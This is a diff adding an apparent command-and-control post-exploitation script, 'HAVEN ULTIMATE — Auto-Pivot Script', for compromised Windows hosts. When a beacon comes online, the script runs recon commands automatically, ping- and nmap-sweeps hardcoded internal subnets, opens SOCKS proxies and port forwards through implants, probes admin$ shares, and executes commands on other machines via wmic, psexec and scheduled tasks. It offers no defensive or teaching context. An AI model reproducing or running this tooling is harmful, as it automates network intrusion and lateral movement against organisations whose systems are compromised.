@@ -1,0 +1,182 @@
+# ================================================================
+# HAVEN ULTIMATE — Auto-Pivot Script
+# Automatically discovers and pivots through internal networks
+# ================================================================
+
+# ─── Global Variables ────────────────────────────────────────────
+
+$auto_pivot_enabled = true;
+$auto_pivot_networks = ["192.168.1.0/24", "10.0.0.0/24", "172.16.0.0/24", "192.168.0.0/24"];
+$auto_pivot_scanned = [];
+$auto_pivot_discovered = [];
+
+# ─── Event Handlers ─────────────────────────────────────────────
+
+# Trigger when a beacon comes online
+on beacon_online {
+    console("[*] Beacon online: " + $1);
+    console("[*] Running initial reconnaissance on " + $1);
+    
+    # Get basic system information
+    beacon($1, "whoami");
+    beacon($1, "ipconfig");
+    beacon($1, "systeminfo");
+    beacon($1, "netstat -an");
+    beacon($1, "arp -a");
+    beacon($1, "route print");
+    
+    # Check for internal networks
+    if ($auto_pivot_enabled) {
+        console("[*] Starting auto-pivot scan for " + $1);
+        $auto_pivot_scan_networks($1);
+    }
+}
+
+# Trigger on heartbeat to check for new networks
+on beacon_heartbeat {
+    # $1 = implant_id
+    if ($auto_pivot_enabled) {
+        $auto_pivot_check_networks($1);
+    }
+}
+
+# Trigger when a task completes
+on task_completed {
+    # $1 = task_id
+    console("[*] Task completed: " + $1);
+}
+
+# ─── Functions ──────────────────────────────────────────────────
+
+# Scan networks for potential pivots
+function auto_pivot_scan_networks($implant_id) {
+    console("[*] Scanning for pivots on " + $implant_id);
+    
+    # Get network interfaces
+    beacon($implant_id, "ipconfig | findstr IPv4");
+    
+    # Scan each network
+    foreach $network in $auto_pivot_networks {
+        if ($network not in $auto_pivot_scanned) {
+            console("[*] Scanning network: " + $network);
+            beacon($implant_id, "ping -n 1 -l 0 " + $network);
+            beacon($implant_id, "nmap -sn " + $network + " 2>nul");
+            $auto_pivot_scanned_push($network);
+        }
+    }
+}
+
+# Check for new networks
+function auto_pivot_check_networks($implant_id) {
+    # Check if new subnets are reachable
+    console("[*] Checking for new networks from " + $implant_id);
+    beacon($implant_id, "route print | findstr 0.0.0.0");
+    beacon($implant_id, "arp -a | findstr dynamic");
+}
+
+# Discover and pivot to a target
+function auto_pivot_to_target($implant_id, $target, $port) {
+    console("[*] Pivoting to " + $target + ":" + $port + " from " + $implant_id);
+    
+    # Create SOCKS proxy through the implant
+    socks($implant_id, 1080);
+    
+    # Create port forward to target
+    portfwd($implant_id, $port, $target, $port);
+    
+    $auto_pivot_discovered_push($target + ":" + $port);
+}
+
+# Scan a specific host
+function auto_pivot_scan_host($implant_id, $target) {
+    console("[*] Scanning host: " + $target);
+    beacon($implant_id, "nmap -p 445,3389,5985,5986,80,443,22,21,25,135,139,445 " + $target);
+    beacon($implant_id, "ping -n 1 " + $target);
+}
+
+# Check for admin shares
+function auto_pivot_check_admin($implant_id, $target) {
+    console("[*] Checking admin access to " + $target);
+    beacon($implant_id, "net use \\\\" + $target + "\\admin$");
+}
+
+# Execute lateral movement
+function auto_pivot_lateral($implant_id, $target, $command) {
+    console("[*] Executing lateral command on " + $target + ": " + $command);
+    
+    # Try multiple methods
+    beacon($implant_id, "wmic /node:" + $target + " process call create \"" + $command + "\"");
+    beacon($implant_id, "psexec \\\\" + $target + " -s -d cmd.exe /c \"" + $command + "\"");
+    beacon($implant_id, "schtasks /create /s " + $target + " /tn temp_task /tr \"" + $command + "\" /sc onstart /f");
+}
+
+# ─── Utility Functions ──────────────────────────────────────────
+
+# Push to scanned array
+function auto_pivot_scanned_push($item) {
+    $auto_pivot_scanned = $auto_pivot_scanned + $item;
+}
+
+# Push to discovered array
+function auto_pivot_discovered_push($item) {
+    $auto_pivot_discovered = $auto_pivot_discovered + $item;
+}
+
+# Check if network already scanned
+function auto_pivot_is_scanned($network) {
+    foreach $scanned in $auto_pivot_scanned {
+        if ($scanned == $network) {
+            return true;
+        }
+    }
+    return false;
+}
+
+# Check if target already discovered
+function auto_pivot_is_discovered($target) {
+    foreach $discovered in $auto_pivot_discovered {
+        if ($discovered == $target) {
+            return true;
+        }
+    }
+    return false;
+}
+
+# ─── Commands ────────────────────────────────────────────────────
+
+# Manual pivot trigger
+function pivot_scan($implant_id) {
+    console("[*] Manual pivot scan on " + $implant_id);
+    $auto_pivot_scan_networks($implant_id);
+}
+
+# Manual lateral command
+function lateral_exec($implant_id, $target, $command) {
+    console("[*] Executing lateral command from " + $implant_id + " to " + $target);
+    $auto_pivot_lateral($implant_id, $target, $command);
+}
+
+# Enable/disable auto-pivot
+function pivot_enable() {
+    $auto_pivot_enabled = true;
+    console("[*] Auto-pivot enabled");
+}
+
+function pivot_disable() {
+    $auto_pivot_enabled = false;
+    console("[*] Auto-pivot disabled");
+}
+
+# Show discovered targets
+function pivot_list() {
+    console("[*] Discovered targets:");
+    foreach $target in $auto_pivot_discovered {
+        console("  - " + $target);
+    }
+}
+
+# ─── Console Commands ──────────────────────────────────────────
+
+# Register console commands
+console("[*] Auto-pivot script loaded");
+console("[*] Commands: pivot_scan <implant>, lateral_exec <implant> <target> <command>, pivot_enable, pivot_disable, pivot_list");
